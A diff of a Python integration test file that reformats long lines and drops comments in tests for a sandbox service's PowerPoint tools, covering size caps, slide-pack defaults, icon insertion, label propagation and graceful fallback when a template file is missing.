@@ -1840,7 +2002,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     assert mut_err.is_error
     assert world["credit"] in labels(mut_err) and world["falcon"] in labels(mut_err)
 
-    # 4b. L2: Inline image_b64 in office_mutate is rejected server-side (cannot bypass H1 caps)
     inline_res = await tool(
         core,
         stack,
@@ -1848,21 +2009,26 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
         "office_mutate",
         {
             "artifact_id": base_art,
-            "operations": [{"op": "add_image", "slide_index": 0, "image_b64": base64.b64encode(img_bytes).decode()}],
+            "operations": [
+                {"op": "add_image", "slide_index": 0, "image_b64": base64.b64encode(img_bytes).decode()}
+            ],
         },
     )
     assert inline_res.is_error and "image_path or image_artifact_id" in text(inline_res)
 
-    # 4c. N3: Aggregate package budget (>9.5 MB) rejects BEFORE worker hits 10 MB output limit
     import random
 
     big_imgs = []
     for seed in range(3):
         rnd = random.Random(seed)
         b_io = io.BytesIO()
-        Image.frombytes("RGB", (1250, 1200), rnd.randbytes(1250 * 1200 * 3)).save(b_io, format="PNG", compress_level=1)
+        Image.frombytes("RGB", (1250, 1200), rnd.randbytes(1250 * 1200 * 3)).save(
+            b_io, format="PNG", compress_level=1
+        )
         big_imgs.append(
-            await artifact(core, stack, "personal_ana", ep, [world["credit"]], f"big_{seed}.png", b_io.getvalue())
+            await artifact(
+                core, stack, "personal_ana", ep, [world["credit"]], f"big_{seed}.png", b_io.getvalue()
+            )
         )
     over_budget = await tool(
         core,
@@ -1873,24 +2039,26 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
             "format": "pptx",
             "path": "decks/over_budget.pptx",
             "title": "Over Budget",
-            "sections": [{"heading": f"S{i}", "image": {"artifact_id": aid}} for i, aid in enumerate(big_imgs)],
+            "sections": [
+                {"heading": f"S{i}", "image": {"artifact_id": aid}} for i, aid in enumerate(big_imgs)
+            ],
         },
     )
     assert over_budget.is_error and "aggregate size" in text(over_budget)
 
-    # 5. M6: template_only=True on office_inspect + .potx export sets kind='pptx' and render_mode='pptx'
     insp_only = await tool(core, stack, t, "office_inspect", {"artifact_id": base_art, "template_only": True})
     assert not insp_only.is_error, text(insp_only)
     insp_p = payload(insp_only)
     assert insp_p["slides"] == [] and "template_info" in insp_p
 
-    # Write a .potx in /work and export it
     put = await tool(
         core,
         stack,
         t,
         "python",
-        {"code": f"import base64; open('corp.potx','wb').write(base64.b64decode({base64.b64encode(base_deck).decode()!r}))"},
+        {
+            "code": f"import base64; open('corp.potx','wb').write(base64.b64decode({base64.b64encode(base_deck).decode()!r}))"
+        },
     )
     assert not put.is_error, text(put)
     exp = await tool(core, stack, t, "export", {"path": "corp.potx"})
@@ -1899,7 +2067,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     rec = core.get(f"{s}/v1/artifacts/{exp_art_id}").json()
     assert rec["kind"] == "pptx" and rec["render_mode"] == "pptx"
 
-    # 6. Low: _whitelist_worker_meta clamps template-controlled strings
     clamped = _whitelist_worker_meta(
         {
             "theme_applied": "T" * 500,
@@ -1910,7 +2077,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     assert len(clamped["theme_applied"]) == 64
     assert len(clamped["layouts_used"]) == 40 and all(len(x) == 80 for x in clamped["layouts_used"])
     assert len(clamped["warnings"]) == 50 and all(len(x) == 300 for x in clamped["warnings"])
-
 
 
 async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack, world, task):
@@ -1930,7 +2096,6 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
     from sandbox_mcp.office import inspect_pptx_template_bytes
 
     s = stack["session"].url
-    # Build a corporate .potx pack with an accessible Icon Library slide (reusing unit test helper)
     sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "services" / "sandbox-mcp" / "tests"))
     from test_pptx_corporate import _build_pack_with_accessible_icon_sheet
 
@@ -1945,10 +2110,14 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
     logo_uri = await ArtifactStore().put("slide-packs", 0, "acme-logo.png", logo_bytes)
     logo_sha = hashlib.sha256(logo_bytes).hexdigest()
 
-    # Grant platform_admin to 'ana' for test setup (or create a dedicated admin principal)
     core.post(
         f"{s}/v1/principals",
-        json={"principal_id": "sbx_sp_admin", "display_name": "Slide Pack Admin", "groups": ["credit"], "active": True},
+        json={
+            "principal_id": "sbx_sp_admin",
+            "display_name": "Slide Pack Admin",
+            "groups": ["credit"],
+            "active": True,
+        },
     )
     core.post(
         f"{s}/v1/roles",
@@ -1981,14 +2150,12 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
     try:
         t = task(space="personal_ana")
 
-        # 1. Discover slide packs via MCP
         listed = await tool(core, stack, t, "office_slide_packs", {})
         assert not listed.is_error, text(listed)
         lp = payload(listed)
         assert lp["effective_default_slug"] == "acme-global"
         assert any(p["slug"] == "acme-global" and p["icon_count"] == 3 for p in lp["slide_packs"])
 
-        # 2. Inspect default slide pack and search its accessible icons by alt-text
         insp = await tool(core, stack, t, "office_slide_pack_inspect", {"icon_query": "logistics"})
         assert not insp.is_error, text(insp)
         ip = payload(insp)
@@ -1996,7 +2163,6 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
         assert ip["icon_count"] == 3
         assert ip["icons"] and ip["icons"][0]["id"] == "supply_chain"
 
-        # 3. office_create WITHOUT template_artifact_id or slide_pack AUTOMATICALLY uses 'acme-global'!
         auto_deck = await tool(
             core,
             stack,
@@ -2011,7 +2177,11 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
                         "heading": "Core Initiatives",
                         "icon_items": [
                             {"icon": "supply_chain", "heading": "Logistics", "text": "Faster fulfillment."},
-                            {"icon": "pack:cyber_shield", "heading": "Security", "text": "Zero-trust controls."},
+                            {
+                                "icon": "pack:cyber_shield",
+                                "heading": "Security",
+                                "text": "Zero-trust controls.",
+                            },
                         ],
                     }
                 ],
@@ -2023,17 +2193,17 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
         assert ap["slide_pack_used"]["slug"] == "acme-global"
         assert set(ap.get("pack_icons_used") or []) == {"supply_chain", "cyber_shield"}
 
-        # Inspect generated zip: carries ACME CORP GLOBAL DEFAULT footer + cloned SVG icon + logo!
         art_rec = core.get(f"{s}/v1/artifacts/{ap['artifact_id']}").json()
         deck_bytes = await ArtifactStore().get(art_rec["uri"])
         with zipfile.ZipFile(io.BytesIO(deck_bytes)) as zf:
             names = set(zf.namelist())
             assert any(n.startswith("ppt/media/") and n.endswith(".svg") for n in names)
-            all_slide_xml = b"".join(zf.read(n) for n in names if n.startswith("ppt/slides/slide") and n.endswith(".xml")).decode()
+            all_slide_xml = b"".join(
+                zf.read(n) for n in names if n.startswith("ppt/slides/slide") and n.endswith(".xml")
+            ).decode()
             assert "ACME CORP GLOBAL DEFAULT" in all_slide_xml
             assert "Global supply chain and logistics delivery truck" in all_slide_xml
 
-        # 4. Opting out with slide_pack='none' creates standalone deck without template
         opt_out = await tool(
             core,
             stack,
@@ -2052,7 +2222,6 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
         assert op["template_used"] is False
         assert "slide_pack_used" not in op
 
-        # 5. office_mutate with pack:cyber_shield automatically pulls corporate icon from default slide pack
         mut = await tool(
             core,
             stack,
@@ -2060,7 +2229,15 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
             "office_mutate",
             {
                 "artifact_id": op["artifact_id"],
-                "operations": [{"op": "add_icon", "slide_index": 1, "icon": "pack:cyber_shield", "x_in": 9.5, "y_in": 1.4}],
+                "operations": [
+                    {
+                        "op": "add_icon",
+                        "slide_index": 1,
+                        "icon": "pack:cyber_shield",
+                        "x_in": 9.5,
+                        "y_in": 1.4,
+                    }
+                ],
             },
         )
         assert not mut.is_error, text(mut)
@@ -2068,8 +2245,6 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
         assert mp["operations_applied"][0]["icon"] == "cyber_shield"
         assert mp["operations_applied"][0]["icon_source"] == "slide_pack"
 
-        # 5b. v2 M4 + Low 1: render_deliverable(format='pptx') applies slide_pack & explicit slide_pack works
-        #     even when use_default_slide_pack=False!
         rd = await tool(
             core,
             stack,
@@ -2083,7 +2258,9 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
                 "sections": [
                     {
                         "heading": "Highlights",
-                        "icon_items": [{"icon": "pack:cyber_shield", "heading": "Security", "text": "Verified."}],
+                        "icon_items": [
+                            {"icon": "pack:cyber_shield", "heading": "Security", "text": "Verified."}
+                        ],
                     }
                 ],
             },
@@ -2094,15 +2271,16 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
         assert rdp["slide_pack_used"]["slug"] == "acme-global"
         assert "cyber_shield" in (rdp.get("pack_icons_used") or [])
 
-        # 5c. v2 M3: Large default pack (~8.4 MB) + ~1.3 MB caller section image
-        #     both load cleanly under separate pack/caller budgets and return a branded deck!
         import base64 as _b64
         import os as _os
 
         from PIL import Image as _PilImg
 
         large_buf = io.BytesIO()
-        with zipfile.ZipFile(io.BytesIO(pack_bytes), "r") as zin, zipfile.ZipFile(large_buf, "w", zipfile.ZIP_STORED) as zout:
+        with (
+            zipfile.ZipFile(io.BytesIO(pack_bytes), "r") as zin,
+            zipfile.ZipFile(large_buf, "w", zipfile.ZIP_STORED) as zout,
+        ):
             for item in zin.infolist():
                 zout.writestr(item.filename, zin.read(item.filename))
             noise_buf = io.BytesIO()
@@ -2135,7 +2313,9 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
             stack,
             t,
             "python",
-            {"code": f"import base64; open('sec_photo.png','wb').write(base64.b64decode({_b64.b64encode(sec_img_bytes).decode()!r}))"},
+            {
+                "code": f"import base64; open('sec_photo.png','wb').write(base64.b64decode({_b64.b64encode(sec_img_bytes).decode()!r}))"
+            },
         )
         heavy_deck = await tool(
             core,
@@ -2146,17 +2326,21 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
                 "format": "pptx",
                 "path": "decks/heavy_pack_plus_img.pptx",
                 "title": "Heavy Pack With Caller Photo",
-                "sections": [{"heading": "Visual", "bullets": ["Branded with caller photo."], "image": {"path": "sec_photo.png"}}],
+                "sections": [
+                    {
+                        "heading": "Visual",
+                        "bullets": ["Branded with caller photo."],
+                        "image": {"path": "sec_photo.png"},
+                    }
+                ],
             },
         )
         assert not heavy_deck.is_error, text(heavy_deck)
         hdp = payload(heavy_deck)
         assert hdp["template_used"] is True
         assert hdp["slide_pack_used"]["slug"] == "acme-global"
-        pack_uri = large_pack_uri  # point step 6's unlink at the currently active blob!
+        pack_uri = large_pack_uri
 
-        # 6. H4: If the auto-default slide pack's backing file disappears, office_create falls back cleanly
-        #    with a warning (no hard failure, no host path leaked); explicit slide_pack fails cleanly with no path leak.
         Path(pack_uri.removeprefix("file://")).unlink()
         fb_deck = await tool(
             core,
@@ -2167,7 +2351,9 @@ async def test_corporate_slide_pack_discovery_auto_default_and_icons(core, stack
                 "format": "pptx",
                 "path": "decks/fallback_after_missing_pack.pptx",
                 "title": "Resilient Deck",
-                "sections": [{"heading": "Overview", "bullets": ["Still works when default pack blob is gone."]}],
+                "sections": [
+                    {"heading": "Overview", "bullets": ["Still works when default pack blob is gone."]}
+                ],
             },
         )
         assert not fb_deck.is_error, text(fb_deck)
@@ -2207,7 +2393,6 @@ async def test_office_preview_slides_visual_qa_and_ifc_labels(core, stack, world
     s = stack["session"].url
     t = task(space="personal_ana", who="ana")
 
-    # 1. Create a deck via office_create and verify `qa` report is returned cleanly
     res = await tool(
         core,
         stack,
@@ -2236,7 +2421,6 @@ async def test_office_preview_slides_visual_qa_and_ifc_labels(core, stack, world
     assert out_p["qa"]["passed"] is True
     assert out_p["qa"]["score"] >= 95
 
-    # 2. Label the deck with a restricted label (`world["credit"]`) and preview via artifact_id
     art_id = out_p["artifact_id"]
     art_rec = core.get(f"{s}/v1/artifacts/{art_id}").json()
     from conclave_mcp_kit import ArtifactStore
@@ -2256,9 +2440,7 @@ async def test_office_preview_slides_visual_qa_and_ifc_labels(core, stack, world
         {"artifact_id": labeled_art, "slides": [0, 1], "include_qa": True},
     )
     assert not prev.is_error, text(prev)
-    # IFC label propagation check: preview MUST carry the artifact's label_id!
     assert world["credit"] in (prev.meta["conclave"]["label_ids"] if prev.meta else [])
-    # Verify structured JSON text block + 2 real rendered PNG/JPEG ImageContent blocks
     prev_p = payload(prev)
     assert prev_p["slide_count"] == 2
     assert len(prev_p["rendered_slides"]) == 2
